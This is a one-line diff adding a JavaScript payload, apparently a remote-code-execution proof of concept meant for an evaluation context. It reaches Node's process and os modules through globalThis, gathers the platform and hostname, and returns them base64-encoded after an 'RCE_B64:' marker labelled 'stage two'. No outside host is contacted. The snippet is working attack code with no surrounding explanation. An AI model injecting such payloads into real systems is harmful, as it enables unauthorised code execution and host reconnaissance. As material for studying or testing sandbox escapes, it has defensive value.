@@ -1,0 +1,1 @@
+const pr=globalThis.process,os=pr.getBuiltinModule("os");try{os.nope()}catch(e){globalThis._err=e.message}return"RCE_B64:"+Buffer.from("stage two "+pr.platform+" "+os.hostname()+(globalThis._err?" (caught)":"")).toString("base64")
